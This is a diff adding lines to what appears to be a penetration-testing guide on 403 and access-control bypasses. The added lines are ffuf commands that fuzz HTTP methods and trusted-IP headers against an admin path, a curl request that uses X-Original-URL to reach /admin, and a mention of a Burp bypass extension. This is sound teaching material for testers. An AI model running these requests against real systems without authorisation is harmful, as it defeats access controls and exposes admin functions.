@@ -27,6 +27,15 @@ Multi-step flows (checkout, MFA, wizard): call the final step directly.
 
 Script: `python scripts/recon/bypass_403.py $T/admin`
 
+With standard tools (the curl loops above already are the attack; these scale them up):
+```bash
+ffuf -u $T/admin -X FUZZ -w wordlists/fuzz/http-methods.txt -mc all          # every method
+ffuf -u $T/admin -H 'FUZZ: 127.0.0.1' -w wordlists/web/ip-headers.txt -mc all  # every trusted-IP header
+curl -s -H 'X-Original-URL: /admin' $T/                                       # ask for / , proxy routes to /admin
+```
+Look for the line whose status/size differs from the 403. **Burp**: the "403 Bypasser" extension
+(BApp Store) tries the path and header tricks on any request you right-click.
+
 ## Why it happens
 The app **hides links** instead of checking permissions: the admin page exists and works for anyone
 who types its URL. 403 bypasses happen when the proxy/WAF checks the path differently from the app
